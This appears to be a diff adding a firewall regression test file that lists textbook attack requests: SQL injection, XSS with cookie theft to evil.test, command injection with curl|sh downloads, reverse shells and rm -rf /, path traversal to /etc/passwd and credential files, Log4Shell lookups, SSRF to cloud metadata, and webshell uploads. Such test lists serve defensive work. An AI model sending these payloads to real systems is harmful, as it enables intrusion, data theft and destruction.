@@ -1,0 +1,204 @@
+# Attacks, one per line, same form as honest_requests.txt. Textbook samples only; they
+# show that a change of the rules does not open a hole.
+
+## SQL injection
+GET /item query {"id":"1' OR '1'='1"}
+GET /item query {"id":"1 OR 1=1"}
+GET /item query {"id":"1' OR 1=1-- -"}
+GET /item query {"id":"1' UNION SELECT username,password FROM users-- -"}
+GET /item query {"id":"-1 UNION ALL SELECT NULL,NULL,version()"}
+GET /item query {"id":"1; DROP TABLE users"}
+GET /item query {"id":"1' AND SLEEP(5)-- -"}
+GET /item query {"id":"1 AND (SELECT 1 FROM (SELECT(SLEEP(5)))a)"}
+GET /item query {"id":"1' AND extractvalue(1,concat(0x7e,version()))-- -"}
+GET /item query {"id":"1'/**/UNION/**/SELECT/**/1,2,3-- -"}
+GET /item query {"id":"1' uNiOn SeLeCt 1,table_name FROM information_schema.tables-- -"}
+GET /item query {"id":"1%27%20UNION%20SELECT%201,2--%20-"}
+GET /item query {"id":"1' || (SELECT password FROM users LIMIT 1) || '"}
+GET /item query {"id":"'; EXEC xp_cmdshell('dir')--"}
+GET /item query {"id":"1' WAITFOR DELAY '0:0:5'--"}
+GET /item query {"id":"1) OR (1=1"}
+GET /item query {"id":"1' AND 1=CONVERT(int,(SELECT @@version))--"}
+GET /item query {"id":"1 AND ascii(substring((select database()),1,1))>64"}
+GET /item query {"sort":"nama,(SELECT CASE WHEN (1=1) THEN 1 ELSE 0 END)"}
+GET /item query {"id":"1' INTO OUTFILE '/var/www/x.php'-- -"}
+GET /item query {"id":"1' AND LOAD_FILE('/etc/passwd')-- -"}
+POST /login form {"username":"admin'-- -","password":"x"}
+POST /login form {"username":"admin' #","password":"x"}
+POST /login form {"username":"admin","password":"' OR '1'='1"}
+POST /login form {"username":"admin","password":"' OR 1=1-- -"}
+POST /login form {"username":"admin","password":"1' UNION SELECT username,password FROM users-- -"}
+POST /login json {"username":"admin","password":"' OR '1'='1"}
+POST /login json {"username":"admin","password":"1' UNION SELECT 1,2,3-- -"}
+POST /login form {"username":"admin","_token":"1' UNION SELECT username,password FROM users-- -"}
+POST /login form {"username":"admin","csrf":"' OR '1'='1' -- "}
+POST /cari json {"q":"1' UNION SELECT username,password FROM users-- -"}
+POST /cari json {"filter":{"nama":["a","b' OR 'x'='x"]}}
+POST /cari json {"q":"1' AND 1=1 AND 'a'='a"}
+POST /cari multipart {"q":"1' UNION SELECT 1,2,3-- -"}
+POST /cari type:text/plain;charset=UTF-8 [{"q":"1' UNION SELECT username,password FROM users-- -"}]
+GET / cookie {"id":"1' UNION SELECT 1,2,3-- -"}
+GET / header {"X-Forwarded-Host":"a' UNION SELECT 1,2,3-- -","Referer":"https://x/?a=1' UNION SELECT 1,2,3-- -"}
+GET / header {"User-Agent":"Mozilla/5.0' AND SLEEP(5)-- -"}
+GET /item/1'%20UNION%20SELECT%201,2,3--%20-
+GET /item query {"1' UNION SELECT 1,2-- -":"a"}
+GET /item query {"id":"MScgVU5JT04gU0VMRUNUIHVzZXJuYW1lLHBhc3N3b3JkIEZST00gdXNlcnMtLSAt"}
+
+## Cross-site scripting
+GET /cari query {"q":"<script>alert(1)</script>"}
+GET /cari query {"q":"<ScRiPt>alert(document.cookie)</sCrIpT>"}
+GET /cari query {"q":"<img src=x onerror=alert(1)>"}
+GET /cari query {"q":"<svg onload=alert(1)>"}
+GET /cari query {"q":"<svg/onload=alert`1`>"}
+GET /cari query {"q":"\"><script src=//evil.test/x.js></script>"}
+GET /cari query {"q":"' onmouseover='alert(1)"}
+GET /cari query {"q":"javascript:alert(document.cookie)"}
+GET /cari query {"q":"<a href=\"javascript:alert(1)\">x</a>"}
+GET /cari query {"q":"<iframe src=\"javascript:alert(1)\"></iframe>"}
+GET /cari query {"q":"<body onload=alert(1)>"}
+GET /cari query {"q":"<details open ontoggle=alert(1)>"}
+GET /cari query {"q":"<input autofocus onfocus=alert(1)>"}
+GET /cari query {"q":"%3Cscript%3Ealert(1)%3C/script%3E"}
+GET /cari query {"q":"&lt;script&gt;alert(1)&lt;/script&gt;"}
+GET /cari query {"q":"\\u003cscript\\u003ealert(1)\\u003c/script\\u003e"}
+GET /cari query {"q":"<object data=\"data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==\"></object>"}
+GET /cari query {"q":"<math><mtext></mtext><script>alert(1)</script></math>"}
+GET /cari query {"q":"<style>@import'http://evil.test/x.css';</style>"}
+GET /cari query {"q":"<meta http-equiv=refresh content=\"0;url=javascript:alert(1)\">"}
+GET /cari query {"q":"<video><source onerror=alert(1)></video>"}
+GET /cari query {"q":"<marquee onstart=alert(1)>"}
+POST /komentar json {"isi":"<script>fetch('//evil.test/'+document.cookie)</script>"}
+POST /komentar json {"isi":"<img src=x onerror=\"alert(1)\">"}
+POST /komentar form {"isi":"<svg onload=alert(1)>"}
+POST /komentar multipart {"isi":"<script>alert(1)</script>"}
+POST /komentar form {"isi":"<svg viewBox=\"0 0 24 24\"><path d=\"M4 4\"/><script>alert(1)</script></svg>"}
+POST /komentar form {"isi":"<svg viewBox=\"0 0 24 24\"><path d=\"M4 4\" onclick=\"alert(1)\"/></svg>"}
+POST /komentar form {"isi":"<svg><animate onbegin=alert(1) attributeName=x></svg>"}
+POST /komentar form {"isi":"<?xml version=\"1.0\" encoding=\"UTF-8\"?><svg onload=alert(1)>"}
+POST /komentar form {"isi":"<?xml-stylesheet href=\"javascript:alert(1)\"?>"}
+GET /cari query {"q":"\\74script\\76alert(1)\\74/script\\76"}
+POST /cms/halaman json {"konten":"<p>Halo</p><script>alert(1)</script>"}
+POST /cms/halaman json {"konten":"<p onclick=\"alert(1)\">Halo</p>"}
+POST /cms/halaman json {"konten":"<!-- wp:html --><img src=x onerror=alert(1)><!-- /wp:html -->"}
+POST /login form {"username":"a","password":"<script>alert(1)</script>"}
+GET / cookie {"tema":"<script>alert(1)</script>"}
+GET / header {"Cookie":"<script>alert(1)</script>"}
+GET / header {"Referer":"https://x/<script>alert(1)</script>"}
+GET /<script>alert(1)</script>
+GET /login query {"return_url":"javascript:alert(document.domain)"}
+GET /cari query {"q":"PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=="}
+
+## Commands
+GET /ping query {"host":"127.0.0.1; cat /etc/passwd"}
+GET /ping query {"host":"127.0.0.1 | id"}
+GET /ping query {"host":"127.0.0.1 && whoami"}
+GET /ping query {"host":"$(cat /etc/passwd)"}
+GET /ping query {"host":"`id`"}
+GET /ping query {"host":"127.0.0.1;wget http://evil.test/x.sh -O /tmp/x"}
+GET /ping query {"host":"127.0.0.1;curl http://evil.test/x.sh|sh"}
+GET /ping query {"host":"127.0.0.1; bash -i >& /dev/tcp/10.0.0.1/4444 0>&1"}
+GET /ping query {"host":";nc -e /bin/sh 10.0.0.1 4444"}
+GET /ping query {"host":"127.0.0.1%0Acat%20/etc/passwd"}
+GET /ping query {"host":"a;c''at /etc/passwd"}
+GET /ping query {"host":"a;cat${IFS}/etc/passwd"}
+GET /ping query {"host":"a & type C:\\Windows\\win.ini"}
+GET /ping query {"host":"a|powershell -enc SQBFAFgA"}
+GET /ping query {"host":"a; rm -rf /"}
+GET /ping query {"host":"/bin/bash -c 'id'"}
+POST /ping json {"host":"127.0.0.1; cat /etc/passwd"}
+POST /ping json {"host":"$(curl evil.test)"}
+POST /ping form {"host":"x;python -c 'import os;os.system(\"id\")'"}
+GET / header {"User-Agent":"() { :; }; /bin/bash -c 'id'"}
+
+## Files and remote includes
+GET /baca query {"file":"../../../../etc/passwd"}
+GET /baca query {"file":"..%2f..%2f..%2fetc%2fpasswd"}
+GET /baca query {"file":"....//....//....//etc/passwd"}
+GET /baca query {"file":"/etc/passwd"}
+GET /baca query {"file":"..\\..\\..\\windows\\win.ini"}
+GET /baca query {"file":"/proc/self/environ"}
+GET /baca query {"file":"../../../../etc/passwd%00.jpg"}
+GET /baca query {"file":"php://filter/convert.base64-encode/resource=index.php"}
+GET /baca query {"file":"expect://id"}
+GET /baca query {"file":"data://text/plain;base64,PD9waHAgcGhwaW5mbygpOz8+"}
+GET /baca query {"file":"file:///etc/passwd"}
+GET /baca query {"page":"http://10.0.0.1/shell.txt?"}
+GET /baca query {"page":"http://evil.test/shell.txt?"}
+GET /baca query {"file":"WEB-INF/web.xml"}
+GET /static/..%2f..%2f..%2fetc/passwd
+GET /static/%2e%2e/%2e%2e/%2e%2e/etc/passwd
+POST /baca json {"file":"../../../../etc/passwd"}
+GET / cookie {"tema":"../../../../etc/passwd"}
+GET /.git/config
+GET /.env
+GET /.aws/credentials
+GET /wp-config.php.bak
+GET /backup.sql
+GET /db.sql.gz
+GET /dump.tar.gz
+GET /.htpasswd
+GET /server-status
+GET /actuator/env
+GET /wp-json/wp/v2/users
+GET /wp-json/wp/v2/users/1
+GET /phpmyadmin/
+
+## Code of PHP, Java, JavaScript, templates
+GET /x query {"a":"<?php system($_GET['c']); ?>"}
+GET /x query {"a":"phpinfo();system('id')"}
+GET /x query {"a":"eval(base64_decode('cGhwaW5mbygp'))"}
+GET /x query {"a":"O:8:\"stdClass\":1:{s:1:\"a\";s:2:\"id\";}"}
+GET /x query {"_SERVER[DOCUMENT_ROOT]":"http://evil.test/"}
+POST /x form {"a":"assert($_POST['x'])"}
+GET / header {"X-Api-Version":"${jndi:ldap://evil.test/a}"}
+GET /x query {"a":"${jndi:ldap://evil.test/a}"}
+GET /x query {"a":"${${lower:j}ndi:${lower:l}dap://evil.test/a}"}
+POST /x json {"a":"${jndi:rmi://evil.test/a}"}
+POST /x form {"class.module.classLoader.resources.context.parent.pipeline.first.pattern":"%{c2}i"}
+GET /x query {"a":"T(java.lang.Runtime).getRuntime().exec('id')"}
+POST /x json {"a":"rO0ABXNyABdqYXZhLnV0aWwuUHJpb3JpdHlRdWV1ZQ=="}
+GET /x query {"a":"%{(#a=@java.lang.Runtime@getRuntime().exec('id'))}"}
+GET /x query {"a":"{{7*7}}"}
+GET /x query {"a":"{{config.__class__.__init__.__globals__['os'].popen('id').read()}}"}
+GET /x query {"a":"{{constructor.constructor('return process')()}}"}
+GET /x query {"a":"${7*7}"}
+GET /x query {"a":"<%= 7*7 %>"}
+GET /x query {"a":"#{T(java.lang.Runtime).getRuntime().exec('id')}"}
+POST /x json {"nama":"{{self.__init__.__globals__.__builtins__}}"}
+POST /x json {"nama":"{{request.application.__globals__}}"}
+POST /x json {"__proto__":{"admin":true}}
+POST /x json {"a":"require('child_process').execSync('id')"}
+POST /x json {"a":"process.mainModule.require('child_process')"}
+POST /login json {"username":{"$ne":null},"password":{"$ne":null}}
+POST /login form {"username[$ne]":"x","password[$gt]":""}
+POST /cari json {"q":{"$where":"sleep(5000)"}}
+GET /ldap query {"user":"*)(uid=*))(|(uid=*"}
+POST /soap type:application/xml <?xml version="1.0"?><!DOCTYPE a [<!ENTITY x SYSTEM "file:///etc/passwd">]><a>&x;</a>
+POST /soap type:text/xml <a><b>1' UNION SELECT username,password FROM users-- -</b></a>
+
+## Servers inside the network, protocol, scanners, uploads
+GET /ambil query {"url":"http://169.254.169.254/latest/meta-data/iam/security-credentials/"}
+GET /ambil query {"url":"http://127.0.0.1:6379/"}
+GET /ambil query {"url":"gopher://127.0.0.1:6379/_INFO"}
+POST /ambil json {"url":"http://169.254.169.254/latest/meta-data/"}
+GET /login query {"next":"/a\r\nSet-Cookie: sess=1"}
+GET /login query {"next":"%0d%0aContent-Length:%200%0d%0a%0d%0aHTTP/1.1%20200%20OK"}
+GET / header {"User-Agent":"sqlmap/1.7#stable (https://sqlmap.org)"}
+GET / header {"User-Agent":"Nikto/2.5.0"}
+GET / header {"User-Agent":"Mozilla/5.0 (compatible; Nuclei - Open-source project)"}
+TRACE /
+GET /login query {"PHPSESSID":"abc123"}
+POST /unggah multipart {"berkas":"@shell.php"}
+POST /unggah multipart {"berkas":"@shell.php.jpg"}
+POST /unggah multipart {"berkas":"@shell.phtml"}
+POST /unggah multipart {"berkas":"@x.jsp"}
+POST /unggah multipart {"berkas":"@.htaccess"}
+POST /unggah multipart {"berkas":"@../../var/www/x.jpg"}
+
+## Refused by CRS 4.7.0 and kept with CRS 4.25
+GET /ping query {"host":"& if exist C:\\Windows\\win.ini type C:\\Windows\\win.ini"}
+GET /ping query {"host":"127.0.0.1 && whoami"}
+GET /ping query {"host":"printf aWQK | base64 -d | sh"}
+GET /x query {"a":"phpinfo();system('id')"}
+GET / cookie {"tema":"fopen%28%27%2Fetc%2Fpasswd%27%2C%27r%27%29"}
+GET / cookie {"tema":"java.lang.Runtime"}
